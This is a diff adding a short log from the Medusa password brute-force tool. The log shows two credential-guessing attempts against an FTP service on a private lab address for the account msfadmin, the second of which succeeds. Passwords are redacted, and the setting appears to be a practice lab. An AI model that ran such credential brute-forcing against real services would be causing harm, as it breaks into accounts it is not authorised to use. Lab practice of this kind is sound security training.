@@ -1,0 +1,5 @@
+Medusa v2.3 [http://www.foofus.net] (C) JoMo-Kun / Foofus Networks <jmk@foofus.net>
+
+2026-11-29 16:33:27 ACCOUNT CHECK: [ftp] Host: 192.168.56.102 (1 of 1, 0 complete) User: msfadmin (1 of 1, 0 complete) Password: [REDACTED] (1 of 2 complete)
+2026-11-29 16:33:27 ACCOUNT CHECK: [ftp] Host: 192.168.56.102 (1 of 1, 0 complete) User: msfadmin (1 of 1, 0 complete) Password: [REDACTED] (2 of 2 complete)
+2026-11-29 16:33:27 ACCOUNT FOUND: [ftp] Host: 192.168.56.102 User: msfadmin Password: [REDACTED] [SUCCESS]
